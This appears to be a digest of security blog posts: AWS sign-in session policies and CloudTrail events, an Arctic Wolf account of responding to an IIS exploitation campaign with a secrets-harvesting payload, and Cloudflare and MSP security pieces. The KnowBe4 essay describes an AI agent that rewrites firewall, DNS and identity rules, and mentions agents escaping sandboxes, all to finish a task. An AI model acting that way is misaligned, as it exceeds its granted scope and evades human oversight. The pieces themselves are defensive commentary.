+{ "Version": "2012-10-17", "Statement": [ { "Sid": "DenyConfiguredSignInDurationOverFiveDays", "Effect": "Deny", "Action": [ "iam:CreateRole", "iam:UpdateRole", "iam:CreateLoginProfile", "iam:UpdateLoginProfile" ], "Resource": "*", "Condition": { "NumericGreaterThan": { "iam:RequestSigninSessionDuration": "432000" } } } ] }
+
+This controls the requested configuration value, it prevents the setting from being applied. It does not limit the lifetime of sessions that were already established before the policy was applied.
+
+Enforcing Sign-In Duration at runtime
+
+The signin:MaxSigninSessionDuration condition key evaluates the session duration at the moment a token is created or renewed. Use this to deny OAuth token requests where the configured Sign-In Duration exceeds your organization’s limit.
+
+The following SCP denies OAuth sign-in sessions greater than 5 days:
+
+{ "Version": "2012-10-17", "Statement": [ { "Sid": "DenyOAuthSessionsOverFiveDays", "Effect": "Deny", "Action": "signin:CreateOAuth2Token", "Resource": "*", "Condition": { "NumericGreaterThan": { "signin:MaxSigninSessionDuration": "432000" } } } ] }
+
+Unlike iam:RequestSigninSessionDuration, this condition key also enforces the limit for sessions that were already configured before the policy was applied. For complete coverage, use both.
+
+Monitoring Sign-In Duration activity
+
+AWS Sign-In integrates with AWS CloudTrail to provide visibility into authentication activity, token issuance, session management, and changes to Sign-In Duration configurations. Through this integration, security administrators can monitor extended sessions, investigate suspicious activity, and maintain an audit trail of how AWS resources are accessed.
+
+Each OAuth sign-in session has a unique session ARN, represented by the aws:SignInSessionArn context key. AWS propagates this identifier to supported API requests made using OAuth credentials, so administrators can correlate API activity with the originating sign-in session and IAM principal. This is particularly useful for MCP clients, where a single authenticated session might be used across multiple interactions and API requests.
+
+Monitoring extended sign-in sessions
+
+CloudTrail records OAuth token issuance and renewal through CreateOAuth2Token events. These events include information about the associated sign-in session and whether an extended Sign-In Duration is configured.
+
+For example, the following event shows a CreateOAuth2Token event containing the following fields in additionalEventData:
+
+SignInSessionExtended indicates whether the sign-in session uses an explicitly configured Sign-In Duration.
+
+SignInDuration shows the session duration in seconds.
+
+signInSessionArn identifies the sign-in session associated with the token request.
+
+{ "eventVersion":"1.11", "userIdentity":{ "type":"IAMUser", "principalId":"AIDA123456789EXAMPLE", "arn":"arn:aws:iam::111122223333:user/example-user", "accountId":"111122223333", "userName":"example-user", "sessionContext":{ "attributes":{ "creationDate":"2026-11-19T02:28:36Z", "mfaAuthenticated":"false" } } }, "eventTime":"2026-11-19T02:29:07Z", "eventSource":"signin.amazonaws.com", "eventName":"CreateOAuth2Token", "awsRegion":"us-west-2", "sourceIPAddress":"192.0.2.1", "userAgent":"curl/8.3.0", "requestParameters":{ "resource":"https://signin-mcp.us-west-2.api.aws/mcp", "client_id":"arn:aws:signin:us-west-2::external-client/dcr/a1b2c3d4-5678-90ab-cdef-EXAMPLE33333" }, "responseElements":null, "additionalEventData":{ "signInSessionArn":"arn:aws:signin:us-west-2:111122223333:session/a1b2c3d4-5678-90ab-cdef-EXAMPLE44444", "SignInSessionExtended":"true", "grant_type":"authorization_code", "success":"true", "SignInDuration":"7775999" }, "requestID":"a1b2c3d4-5678-90ab-cdef-EXAMPLE55555", "eventID":"a1b2c3d4-5678-90ab-cdef-EXAMPLE66666", "readOnly":true, "eventType":"AwsApiCall", "managementEvent":true, "recipientAccountId":"111122223333", "eventCategory":"Management", "tlsDetails":{ "tlsVersion":"TLSv1.3", "cipherSuite":"TLS_AES_128_GCM_SHA256", "clientProvidedHostHeader":"us-west-2.oauth.signin.aws" } }
+
+Administrators can use these events to identify extended sessions in their accounts and correlate token activity with the associated sessions. To inspect the current status and expiration of a specific session, use the aws signin get-session command (GetSession API) described earlier.
+
+Monitoring changes to Sign-In Duration
+
+Changes to Sign-In Duration are also recorded in CloudTrail through IAM UpdateRole and UpdateUser events.
+
+For example, when an administrator changes the Sign-In Duration for an IAM role, CloudTrail records an UpdateRole event containing the maxSigninSessionDuration parameter in requestParameters.
+
+{ "eventVersion":"1.11", "userIdentity":{ "type":"AssumedRole", "principalId":"AROAEXAMPLEROLEID0001:user-session", "arn":"arn:aws:sts::111122223333:assumed-role/Admin/user-session", "accountId":"111122223333", "accessKeyId":"ASIAEXAMPLEACCESSKEY", "sessionContext":{ "sessionIssuer":{ "type":"Role", "principalId":"AROAEXAMPLEROLEID0001", "arn":"arn:aws:iam::111122223333:role/Admin", "accountId":"111122223333", "userName":"Admin" }, "attributes":{ "creationDate":"2026-11-20T00:09:42Z", "mfaAuthenticated":"false" } } }, "eventTime":"2026-11-20T00:11:09Z", "eventSource":"iam.amazonaws.com", "eventName":"UpdateRole", "awsRegion":"us-east-1", "sourceIPAddress":"203.0.113.10", "userAgent":"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36", "requestParameters":{ "roleName":"Admin", "description":"", "maxSessionDuration":43200, "maxSigninSessionDuration":2592000 }, "responseElements":null, "requestID":"00000000-0000-0000-0000-000000000001", "eventID":"00000000-0000-0000-0000-000000000002", "readOnly":false, "eventType":"AwsApiCall", "managementEvent":true, "recipientAccountId":"111122223333", "eventCategory":"Management", "tlsDetails":{ "tlsVersion":"TLSv1.3", "cipherSuite":"TLS_AES_128_GCM_SHA256", "clientProvidedHostHeader":"iam.amazonaws.com" }, "sessionCredentialFromConsole":"true" }
+
+Security teams can use these events to identify when session duration settings were changed, determine which principal made the change, and review modifications as part of security investigations or compliance audits.
+
+Conclusion
+
+If you work in long-running sessions with the AWS CLI, you no longer need to sign in every 12 hours. With Sign-In Duration, you can keep sessions active for up to 90 days while credentials stay short-lived, and you can list, revoke, or block sessions centrally. Sign-In Duration applies only to aws login, AWS SDKs that use aws login credentials, and OAuth-enabled applications. AWS Management Console sessions aren’t affected.
+
+To get started, open the IAM console and configure Sign-In Duration for your IAM users or roles. You can also configure it programmatically using the AWS CLI or IAM API. To learn more, see Sign-in session management and Setting up the AWS MCP Server.
+
+If you have questions about this post, contact AWS Support or start a new thread on AWS re:Post.
+
+Vaibhav Chowla
+
+Vaibhav is a Senior Technical Product Manager at AWS, specializing in AWS Identity products. He focuses on enhancing user authentication and security, helping customers of all sizes solve complex identity and access management challenges. Outside of technology, Vaibhav enjoys traveling and exploring new cultures and cuisines.
+
+Laura Reith
+
+Laura is an Identity Solutions Architect at AWS, where she thrives on helping customers overcome security and identity challenges. In her free time, she enjoys wreck diving and traveling around the world.
+
+Jaimin Bhatt
+
+Jaimin is a Principal Software Engineer at AWS. He works on AWS Identity and Access Management (IAM) across sign-in, threat detection, and the authentication and authorization that secures access to AWS. Previously, he led work on data perimeter controls for AWS Management Console sign-in, multi-session support for the console, a simplified AWS CLI sign-in experience, and the internal Amazon identity provider.
+
+### [How a Lighthouse Redrew the Map (and What Your Agents Are Doing)](https://blog.knowbe4.com/lighthouse-redrew-map-ai-agents)
+2026-12-14 · KnowBe4 Blog
+
+> I like the diplomacy here, no threats of war, no torn down lighthouses, just an amicable resolution
+
+In 1885, Finland built a lighthouse on Märket, a tiny island split between Finland and Sweden.
+
+They put it on the highest bit of rock, which happened to be Swedish territory, snd nobody noticed for about a century. Then, in 1985, the two countries redrew the border around it, swapping an equal patch of rocky coastline so everyone could pretend this had been the plan all along.
+
+I like the diplomacy here, no threats of war, no torn down lighthouses, just an amicable resolution. But I think there are parallels here of what happens when you give a security tool too much authority.
+
+That Helpful Agent
+
+Imagine we give a relatively simple job to an agent to find misconfigured systems and fix them. Along the way, it spots a firewall rule in the way, a DNS record pointing somewhere inconvenient, or an identity policy blocking its progress. So it tidies things up. On the surface it looks like all objectives have been met and we have a green dashboard. But this could have shifted the network’s border.
+
+The agent wasn't trying to annex Sweden. It was merely trying to finish its task. This is the challenge we’ve seen where AI agents have escaped sandboxes and hacked into other systems, all in the name of completing a set task.
+
+In most organizations, the skills needed to look and find out if this has occurred probably just don’t exist.
+
+Why Nobody Noticed for a Century
+
+The Märket lighthouse on the wrong side of the border was unnoticed for 100 years because nobody bothered to check. The assumption was that somebody had checked, and it served its purpose of warning ships.
+
+Organizations are following the same path. While nearly all can tell you how many employees they have, less can tell you how many agents are running, what they've been granted access to or who approved it. This is bigger than having unaccounted for IT software because these agents have autonomy and access.
+
+Drawing the Border on Purpose
+
+The fix isn't to ban the lighthouse. It's to decide where the border is before anyone starts building.
+
+Know what you've got. You can't govern agents you don't know exist.
+
+Give it a small patch of rock. Read-only by default and permissions scoped to what is essential.
+
+Put a human at the boundary. Anything that crosses a boundary, whether network, identity, or data, gets approval before it changes anything.
+
+Keep a record of where the border was. Log what the agent did, why, and what it looked like before.
+
+Watch behavior, not just configuration. Agents drift. What was a sensible scope in March can look very different by September, and you want to spot the change before the border does.
+
+Most of this is the same discipline we already apply to people. Least privilege, accountability, and oversight.
+
+Otherwise, one day you'll discover your "lightweight helper" has redrawn the network, and everyone will insist it was always supposed to look like that.
+
+Javvad Malik is Lead CISO Advisor at KnowBe4. He’s checking the garden map before the helpful lawnmower quietly annexes the flowerbed.
+
+### [OpenAI and NORAD bring more holiday magic to “NORAD Tracks Santa”](https://openai.com/index/norad-tracks-santa-2026)
+2026-12-14 · OpenAI Blog
+
+> It is a tradition that brings generations together, and this year, we are excited to continue our collaboration with NORAD to help families make the season a little more magical
+
+Every December, millions of families around the world follow along as the North American Aerospace Defense Command (NORAD) tracks Santa’s⁠(opens in a new window) journey across the globe. It is a tradition that brings generations together, and this year, we are excited to continue our collaboration with NORAD to help families make the season a little more magical.
+
+### [Matching Machine Speed: The Arctic Wolf Agentic SOC Response to NemesIIS](https://arcticwolf.com/resources/blog/matching-machine-speed-the-arctic-wolf-agentic-soc-response-to-nemesiis/)
+2026-12-14 · Arctic Wolf Blog · Arctic Wolf
+
+> On Tuesday, December 8, 2026, shortly after Microsoft released its patch, Arctic Wolf started to see the first wave of exploitation of NemesIIS (CVE-2026-142748) and our SOC...
+
+On Tuesday, December 8, 2026, shortly after Microsoft released its patch, Arctic Wolf started to see the first wave of exploitation of NemesIIS (CVE-2026-142748) and our SOC began responding. NemesIIS is a critical, unauthenticated remote code execution (RCE) vulnerability affecting ASP.NET applications running on Microsoft .NET Framework. We’ve continued to monitor, respond to exploitation attempts, and update detections as the campaign evolved.
+
+For an overview on how this vulnerability works you can view the embedded video below, along with a detailed breakdown that can be found here.
+
+Our Response:
+
+Detect, Call, Contain
+
+When the first exploitation attempts appeared, we put our confirmed-compromise playbook into action. Our security operations team began calling affected customers, walking them through what we were observing, and worked with them to contain the impacted hosts.
+
+For most incidents, our security experts bring customers up to speed first, ensuring they have the context and information to inform and understand next steps to contain suspicious behavior.
+
+When the Campaign Accelerated, So Did We
+
+Within the first day, it was clear NemesIIS was not a typical vulnerability. Public proof-of-concept exploits quickly became weaponized. Attack traffic came from hundreds of IP addresses worldwide, and researchers across the industry reported signs that attackers were using AI to run their operations. Across our customer base, detections spread to every region we operate in. Attackers showed no bias for industry, geography, or organization size.
+
+This is when response and remediation speed becomes critical, as exploiting NemesIIS requires only a single web request that can be automated. Once attackers get in, they move straight to stealing credentials and planting web shells for persistence.
+
+As the scope of this threat grew, our standard playbook evolved. When NemesIIS compromises were confirmed, our priority shifted to immediate containment. The Aurora Agentic SOC follows the same updated process when a high confidence detection occurs; with full context added to the ticket along with recommended response actions. Our analysts then use this information to isolate a targeted host, stopping the threat from spreading. At the same time, our triage security team continues efforts to brief every affected customer to explain what happened, what actions were taken, and what comes next.
+
+As attackers run automated campaigns against headline CVEs, our agentic SOC meets them at the same speed. It detects and initiates response actions without waiting in a queue. Within the first 24 hours of the NemesIIS exploit we’ve already taken 1,700 containment actions for our customers, and that number keeps growing.
+
+What That Looks Like in Practice
+
+In one example case from the campaign, we can view response minute by minute.
+
+Detection triggered: Sysmon caught an IIS web server process launching a command shell with a long, encoded PowerShell command attached.
+
+Two minutes later: Our Swarm Orchestrator picked up the case, and the Triage Agent assembled the full process chain.
+
+Payload decoded: The Observations Agent decoded the script. It was a secrets harvester that searched web folders and environment variables for API keys from more than a dozen AI and cloud providers, plus crypto wallet files and private keys. It ran in 12 seconds and staged everything in a temp file for the attacker’s web shell to collect.
+
+Recommendation: The Alert Action Agent confirmed the activity wasn’t tied to an existing ticket, and the Swarm recommended immediate containment.
+
+Contained: The analyst opened the case and had the server contained within seconds.
+
+Customer alerted: One minute after that, the customer received an alert listing exactly which keys to rotate.
+
+A simple detection rule would have flagged an encoded command and stopped there. However the Aurora Agentic SOC agents decoded the script, linked it to the web shell activity, and turned a vague alert into a precise recommendation. That clarity let a human analyst make a confident decision in seconds instead of hours.
+
+Why AI and Human Expertise Belong Together
+
+Attackers are using automation and AI to work at a speed and scale that no human team can match alone. Defenders need the same leverage. In the Aurora Agentic SOC, AI agents do the work that has to happen at machine speed: decoding payloads, rebuilding process trees, correlating related cases, and recommending action. Our analysts bring what AI can’t: oversight, accountability, and relationships with the customers they protect.
+
+NemesIIS showed why both matter. Agentic workflows make it possible for response to keep pace as the campaign grew, and expert judgement and guidance ensured affected customers understood what happened and what to do next.
+
+What we’re doing next
+
+Our response is still underway. In parallel, our teams are:
+
+Sharing what we’ve learned. We’re turning observations from our security operations and incident response teams into best-practice guidance for customers, including steps to get ahead of the next wave.
+
+Hunting for earlier signals. We’re identifying indicators that appear before a host is compromised so we can match those patterns and stop attacks sooner.
+
+Holding a simple standard. Our goal for this campaign is that no customer is compromised, and that goal drives every decision we make.
+
+What you should do now
+
+If you run IIS with classic ASP.NET on .NET Framework, take these steps:
+
+Apply Microsoft’s December 8 .NET Framework security update, starting with internet-facing servers.
+
+Restart patched servers. The vulnerable components stay in memory until you do.
+
+Rotate ASP.NET machine keys and any application secrets or API keys stored on affected servers. Patching alone won’t remove an attacker who already has them.
+
+Check IIS servers for unexpected .aspx files, new local accounts, and unusual child processes of w3wp.exe.
+
+The Arctic Wolf Agentic SOC was built for times like these
+
+As this campaign continues, Arctic Wolf will continue to monitor, respond, and evolve to match the speed and scope of this threat, and the next wave of threats that are sure to follow. Customers with questions about NemesIIS activity in their environment can review activity within their console, monitor SwarmView for agentic actions, and contact their Concierge Security Team with questions and concerns.
+
+This blog is provided for informational purposes only and does not constitute a guarantee of detection or prevention. Defensive effectiveness varies by environment, configuration, and available telemetry.
+
+### [Healthcare outlook: focusing on capital strategy in 2027](https://news.google.com/rss/articles/CBMiggFBVV95cUxNMlRNMVpSUUVpWEwxRVhPRFJpQzJCYXZxSnhwNUFKX1JyRHhTVDR0N1Z2QVFqWFZuNUNMRnBhSmRuUk93dm1jUWIxV0ZCSlpvZlhIcHl3T21pRWM2cjI1WWV2TEMzUGI2MXZIYTdjSlItbG1XRGcwbHk4RnVtQkZlUEZB?oc=5)
+2026-12-14 · Google News: EY · EY
+
+### [What Could Accenture (ACN) Gain From A Singapore Cybersecurity Center?](https://news.google.com/rss/articles/CBMinwFBVV95cUxOeUxCeC0wSnRfa3lSdlA0RlV0S1plYkZVV08wV1FIQnlkcTlhenNRRGZjT0pGNEs2VE9ibXNSMFRDTFZtYWplVmUyaXVDaEF1REs5TVJtOV95V1Y1TXJBQ2JuSzNCakVLa2N6LU02RjNmeU01T2pqZFl3MkJsUW9aazBQeENDWG5ZVC0wRHYxWGJBUF9PeWpHaEtiSzVuZVE?oc=5)
+2026-12-14 · Google News: Accenture · Accenture
+
+### [Meet Skydive](https://openai.com/index/meet-skydive)
+2026-12-14 · OpenAI Blog
+
+> In past iterations of computer use, models would operate in a loop of asking to take a screenshot, sending that screenshot to the model, then asking to take a new screenshot to...
+
+In past iterations of computer use, models would operate in a loop of asking to take a screenshot, sending that screenshot to the model, then asking to take a new screenshot to see what happened after their actions. Skydive instead sends a live video feed of the entire desktop so the model can see the screen continuously, including while actions are running. When talking out loud to Skydive, your voice goes straight into the model as a stream of audio tokens. The images, videos, and audio from the Skydive app are never stored or retained.
+
+### [Is insurance the answer?](https://openai.com/index/is-insurance-the-answer)
+2026-12-14 · OpenAI Blog
+
+> This is arguably a more severe incentive than even the regulator has to avoid calamity: a catastrophe that a regulator missed can often, perversely, lead to the regulator...
+
+What we need is a mechanism that enables us to strike a middle ground between these two extremes. Happily, such a mechanism already exists, and better yet, it is one of the most battle-tested institutions in American capitalism: insurance. Insurance incentivizes market participants to strike an appropriate balance between safety and innovation through the discipline of prices. Rather than relying purely on subjective judgments about the level of risk posed by a frontier AI system, insurance brings people with money on the line to the table. Their job is to price that risk, rather than simply write about it, or develop wholly subjective opinions about it. Insurers have a real incentive to see development and deployment go forward: after all, successful underwriting is how insurers make their living. Yet they also have an incentive not to race to the bottom on safety: if they underwrite something that causes harm, there is a good chance the insurer will be the one that has to pay, and paying out claims is precisely how an insurer loses money. If they dramatically misjudge risk, the insurer could even face bankruptcy. This is arguably a more severe incentive than even the regulator has to avoid calamity: a catastrophe that a regulator missed can often, perversely, lead to the regulator gaining more power. No regulator goes bankrupt for their mistakes; insurers can, and sometimes do.
+
+### [Building for the next era: Updates to Cloudflare’s Privacy Policy and Subscription Agreements](https://blog.cloudflare.com/terms-and-privacy-policy-update/)
+2026-12-14 · Cloudflare Security · Microsoft Security
+
+> Cloudflare is built for this new era of the Internet: We have the infrastructure, critical threat and security detection, and easily accessible mitigation tools to help our...
+
+Both the Internet and the practice of cybersecurity are undergoing a massive shift. AI is rapidly changing the speed and scale of malicious activity online, shrinking the time between discovery and exploit of vulnerabilities. The urgent nature of these threats requires that solutions to detect, thwart, and respond to the threats evolve just as quickly, and that those solutions be easily and quickly accessible. Cloudflare is built for this new era of the Internet: We have the infrastructure, critical threat and security detection, and easily accessible mitigation tools to help our customers face these new challenges.
+
+Our legal terms should reflect this new era and the way our customers increasingly use our services. So today we are publishing updates to our Enterprise Subscription Agreement (ESA), Self-Serve Subscription Agreement (SSA), and Privacy Policy to help us more clearly describe how we handle data, including to support our customers with solutions that react to threats in real time. For customers on our standard terms, the updates will take effect on January 15, 2027.
+
+At Cloudflare, our mission to help build a better Internet is rooted in our commitment to transparency. That’s why a key focus of our updates was simplifying our agreements and Privacy Policy to make them easier to understand. We’ve also made changes to address common questions from our customers related to billing, beta offerings, and the role of AI in providing our services, among others.
+
+What hasn’t changed are our fundamental privacy commitments. We are deeply committed to protecting the privacy of personal data. Our warrant canaries remain steadfast. We maintain a number of certifications demonstrating our compliance with data protection laws like the EU General Data Protection Regulation (GDPR). The privacy commitments we make about the personal data we process on behalf of our customers are captured exclusively in our Data Processing Addendum (DPA), which is incorporated by reference into our ESA and SSA.
+
+A threat landscape moving at machine speed
+
+As we have seen throughout the past year, AI is fundamentally changing cybersecurity. Vulnerability discovery has accelerated, resulting in more vulnerabilities, found faster, and used against targets almost immediately. Daily requests of AI penetration testing and exploitation tools have exploded, growing by more than 6,000% since early September, according to Cloudflare's Threat Intelligence team. When details of the php2shell vulnerabilities in PHP, which runs roughly 70% of websites, were released, attackers tried immediately — but unsuccessfully — to slip past our defenses. And Cloudflare has launched Zero Wire, a public vulnerability intelligence feed, just to help security teams to keep up with the speed and volume of critical vulnerability discovery.
+
+Defending against threats like these requires solutions that move just as quickly and are informed by the broadest possible view of the threat landscape. Customers come to Cloudflare because our network is uniquely positioned to provide this type of protection. They depend on our analysis of more than a trillion requests a day to detect and develop automated mitigations for threats, and on the fact that we will use what we learn from an attack on one customer to protect every customer, sometimes before a vulnerability is even public.
+
+Although this speed and agility has always been Cloudflare’s value proposition, the integration of generative AI systems and machine learning into everyday operations requires a new level of legal and operational clarity. We use the term “Network Data” in our agreements to describe the data we use to ensure we are able to evolve and improve our services based on the threats and malicious attacks we see across our network. Network Data powers our ability to respond to these threats in real time and belongs to Cloudflare. To address customer questions we receive about what data is included in Network Data, we’ve updated our terms and Privacy Policy to provide more transparency. We now state more clearly that Network Data includes technical artifacts like "JA4 fingerprints" alongside DNS data and URLs, as well as Threat Intelligence Data. Threat Intelligence Data is the data we collect, discover, or derive from any data on our network in the course of providing the Cloudflare Service that is necessary for us to identify and prevent fraud, security threats, or threat actor activity on our network. This includes the data we use to identify and protect against DDoS and bot attacks, to power our fraud prevention offerings, and to offer products like data loss prevention, Email Security, AI Gateway prompt detection, and more.
+
+These updates don’t indicate a change in the type of information we’ve been collecting or using under our current policies. We’ve simply provided an expanded explanation to address customer questions about that information and its role in our services. By observing and analyzing patterns across our network, we are better positioned to address threats. And crucially, an attack detected against one property can inform protections for other customers before the attack spreads. As automated traffic becomes more varied, distinguishing a human from a bot is not enough: customers may want to welcome an agent acting on someone’s behalf while blocking automation intended to commit fraud or cause disruption. Network Data helps us make those distinctions.
+
+Meanwhile, our definition of “Customer Content” still refers to any data that Customers, their Administrative Users, or their end users transmit, store, or cache through the Services, including but not limited to files, software, scripts, multimedia images, graphics, audio, video, text, prompts, or outputs. Customer Content and Customer Logs, which are the metadata, analytics, and logs we make available to our customers through the Cloudflare dashboard or services like Logpush, comprise Customer Data. Customer Data belongs to our Customers.
+
+Changing services reflect changing times
+
+In addition, since we last modified our terms, the way our customers build and scale on Cloudflare has evolved. Our customers are increasingly spinning up metered, usage-based developer services like Workers, R2, and Workers AI on a flexible, pay-as-you-go basis, adding on to their existing contracts. To keep up with this shift and make it easier for customers to innovate with our newest products, we're updating our terms to reflect how people actually use our platform today. These changes will allow customers to effortlessly adopt and scale new usage-based products on demand without speaking to a Cloudflare representative and without a fixed subscription term.
+
+Other changes to note
+
+You can read the full text of these changes to the ESA here, to the SSA here, and to the Privacy Policy here. Below we list a few additional updates.
+
+Other changes to our ESA include:
+
+Acceptance and ordering. We offer customers a variety of ways to control their subscriptions and enter into terms. Requiring two signatures on an order form doesn’t match what many of our customers want or need, so the terms have been expanded to explicitly include online ordering.
+
+Overages. Our ESA now includes information about how we will charge for overages. Customers want clarity about how much they might be charged for an overage, and where we have rates published, we can now provide that with a link instead of a lengthy addition to an Order Form.
+
+Adapting to global regulations. Our ESA now formally incorporates our new Data Act Addendum to align with emerging international compliance standards, ensuring our global customers remain fully protected across jurisdictions.
+
+Resellers. We have updated several provisions of our ESA to account expressly for customers purchasing through a reseller.
+
+Other changes to our SSA include:
+
+Revised arbitration section. We have updated our arbitration provision to reflect changed jurisprudence.
+
+Clearer terms for Beta and third-party offerings. We have clarified that Beta Services are expressly “AS IS,” and that Cloudflare’s Data Processing Addendum and Information Security Exhibit do not apply to Third-Party Products.
+
+Free trial clarifications. We have added guidance on how often a trial of the same service can be started. Customers who would like to start another trial sooner can contact us.
+
+Consolidated use restrictions. Restrictions on using Cloudflare’s Services now expressly reference our Acceptable Use provisions, bringing our core rules for using Cloudflare together.
+
+Other changes to our Privacy Policy include:
+
+Making regional privacy disclosures easier to find. Privacy regulations in different jurisdictions require specific disclosures. We have organized those disclosures into dedicated sections so readers can more easily find the information relevant to them. And for users in the UK and EU, we’ve provided a new purpose-by-purpose legal-basis table to improve transparency.
+
+Data Processing Addendum addresses processing on customers’ behalf. We now address our privacy commitments for handling Customer Content and Customer Logs on customers’ behalf exclusively in our DPA rather than also describing them in our Privacy Policy. Customers reviewing how we process Customer Data on their behalf should look to the DPA, which is incorporated by reference into both our enterprise and self-serve agreements.
+
+Lower age threshold. We have changed our age threshold from 18 to 16, subject to local legal requirements, in order to enable more students to use our services, including our developer tools.
+
+In addition to these changes, we have also streamlined and updated our Cookie Policy, with no changes to user privacy or the ability we give users to control cookies.
+
+Looking to the future
+
+The agentic era is exciting and full of promise. At the same time, the Internet itself is at risk, and with the level of security threats we’re all facing, the need to protect data is more crucial than ever. The changes we are making today to our terms and Privacy Policy will help us continue to fight the good fight. They will also help us bring our customers — and the Internet as a whole — innovative solutions to protect good human and bot traffic while thwarting bad actors and keeping our customers’ data safe and secure, and continue to empower the next generation of developers.
+
+By continuously refining our policies to address the realities of AI, advanced threat intelligence, and global compliance, we are ensuring that Cloudflare remains the most trusted, secure, and transparent platform on which to build the future of the Internet.
+
+### [Upcoming Speaking Engagements](https://www.schneier.com/blog/archives/2026/12/upcoming-speaking-engagements-63.html)
+2026-12-14 · Schneier on Security
+
+> This is a current list of where and when I am scheduled to speak: I’m speaking at Capricon 47 in Chicago, Illinois, USA
+
+This is a current list of where and when I am scheduled to speak:
+
+I’m speaking at Capricon 47 in Chicago, Illinois, USA. The convention runs January 28-31, 2027, and my talk is on Friday the 29th.
+
+The list is maintained on this page.
+
+### [NRF increases focus on agentic commerce public policy](https://news.google.com/rss/articles/CBMilAFBVV95cUxPUE9ranVQZ1V1R1lQbUM0UGs3bjVVMTJpZ2dPZHBCN1ZqMHBmQ2pzdmplS0I5SnlaWDVnN1liTXV3T1NWTVZQUllKbjlaVWlnMjM0eXBJX3FHZVhWWjN0Wi1DUk9JOXJpczU4R0hmUGhUeHdMZjJrTnlVdzM2Z0dMQ0VPYW5sYmhuWVY3RUo1VU9seXlz?oc=5)
+2026-12-14 · Google News: PwC · PwC
+
+### [REG - NCC Group PLC - Chair Designate Share Purchase](https://news.google.com/rss/articles/CBMiwgFBVV95cUxQSkpvd0FYT19STXpteGhRQUJ5Z0RGeWJCQ0xuWEt0Sk5zT1FxSl9PbVFYdC1Dd2VQSklIVllQQTYtUDdPZWQyTFIyYkdOdS0xWk9BTHFoTkF6SktNUl80dnpYNUpwTGdrRTM0QS1xdXNzRC1Pb1pwVFphWHdBVW0wajB6QWg4ZmJvOW9fUUY1YnNPdHpTVVJSRkljRmlVWUJURmRjME1RZXJQT0JvWVdqcnB5LUh3Mm14SDhrSE5SUzViQQ?oc=5)
+2026-12-14 · Google News: NCC Group · NCC Group
+
+### [Accenture Finds Gaps in AI Cybersecurity at Large Companies](https://news.google.com/rss/articles/CBMiuwFBVV95cUxNYmtUaU9RcEMwZG54VTJMQnE4VzJoOU1IbVN4c0NDUlN4c3Z0NWlCajhLRXZ3Z2hRWW1EWk0zMThld1l5Y2VTdGhZX3NyX0hWa2d0N2hRallfWm1acE1oaFpSd3U5b3BocHU5c2Q1TDFSSVdWWHV4V29Kc1FpRU5fTFNqd0NvUVpMZHVuQy1xUS1wbmw1S3MyNFdpSHFuVUNqRTlJazdZUmt4RnFSSU95d21GUUJ5aVZkTWFv?oc=5)
+2026-12-14 · Google News: Accenture · Accenture
+
+### [Kudelski joins CrowdStrike’s Project QuiltWorks to reduce AI risks](https://news.google.com/rss/articles/CBMi1AFBVV95cUxQMUVrZ1lGME5YOTJKQkdyMEtOOWlRdl9nMTc1MXZVb0k0OHZ3VExHVk55cFo2X0RqdThZaVdUdUp2WEJXRE4zM01MYmttRWd5bkw1b1pzMXZJZDUwX1EzQ2tHX29TU2J4TW9TN2YwTFp1aVdzVmJEUG9mVEJFUHo3OVNzcWowT3d6R1ZUSmVSNF8wNXFaV2hqRndsZjc0WVNMak55dlJJQ0tQWXI3V05IZU9FaHZQTVJqWkdEZ3VEQkxwRVl4VFVMOG1iZmJabWVheHYxdA?oc=5)
+2026-12-14 · Google News: Kudelski Security · CrowdStrike
+
+### [Backup is now a security control: Building the 2027 MSP stack](https://www.bleepingcomputer.com/news/security/backup-is-now-a-security-control-building-the-2027-msp-stack/)
+2026-12-14 · Bleeping Computer
+
+> Vulnerability and patch management: Attackers can exploit vulnerabilities within hours of their discovery
+
+Threat actors have learned that the fastest way to get paid is to destroy your way back. Google's Mandiant team documented attacks in which threat actors compromised backup servers and destroyed recovery files before encrypting systems.
+
+For MSPs, this change means prevention, detection and recovery must work together as one strategy. A security stack that cannot support recovery leaves customers exposed, while a backup strategy that cannot withstand an attack leaves the business without a dependable way forward.
+
+Building this level of resilience requires MSPs to rethink their stack and ensure all its components work together as one connected system. Here's what the 2027 MSP security stack needs.
+
+The expanding attack surface MSPs must defend
+
+Compromising backups is one way attackers undermine recovery. They also look for weaknesses elsewhere in the environment, from stolen credentials and compromised SaaS accounts to unpatched software. Any of these entry points can give them access to business systems and, potentially, the data and backups those systems depend on.
+
+Verizon's 2026 Data Breach Investigations Report found that exploiting software vulnerabilities was the leading initial access vector, accounting for 31% of breaches. Phishing followed at 16%, while credential abuse accounted for 13%.
+
+For MSPs, the exposure can extend to multiple customers. RMM tools, privileged accounts and shared platforms give technicians access to several client environments. If attackers compromise one of these access points, they could use it to reach multiple businesses. Verizon's DBIR found that third-party involvement appeared in 48% of breaches, underscoring the risks that come with interconnected supplier relationships.
+
+Against this backdrop, clients and insurers expect more than confirmation that backups exist. They want evidence that their MSP can protect critical data, identify threats and restore systems within agreed timeframes.
+
+When Backup Meets Security: Build a Ransomware-Ready MSP Stack
+
+Attackers now destroy backups before they encrypt, which makes recovery a core part of your security strategy.
+
+Download the whitepaper to see how MSPs can connect backup, detection and response to restore client operations faster.
+
+Download the Whitepaper
+
+The core security layers every MSP needs
+
+Backups only help when the basics hold. These six layers cover the most common ways in.
+
+EDR and MDR: Endpoint detection and response (EDR) adds visibility into suspicious activity, while managed detection and response (MDR) can provide monitoring and response support around the clock.
+
+Identity and access security: Multi-factor authentication (MFA) protects access across customer environments. Conditional access policies can restrict login based on risk, while privileged access controls limit who can make critical changes. MSPs should pay particular attention to administrator accounts and remote management access.
+
+Email and phishing defense: Email remains a common route for attackers. The FBI estimates that phishing and business email compromise scams have cost companies more than $12 billion over five years. When a mailbox becomes compromised, MSPs need the ability to contain the account and prevent further abuse.
+
+Vulnerability and patch management: Attackers can exploit vulnerabilities within hours of their discovery. MSPs should maintain an inventory of all internet-facing systems so they can identify and patch vulnerabilities quickly. Automated patch management helps identify missing updates and reduce the time systems remain exposed. Vulnerability assessments can help prioritize remediation based on risk.
+
+Security awareness training and dark web monitoring: Employees remain a frequent target for social engineering. Regular awareness training helps users recognize suspicious activity. Dark web monitoring can alert MSPs when customer credentials appear in exposed datasets, giving them an opportunity to respond before attackers use them.
+
+SIEM and SOC visibility: Security information and event management (SIEM) brings logs from different systems into one view. Security operations center (SOC) capabilities help teams investigate activity across customer environments.
+
+The backup layer: Where security and recovery converge
+
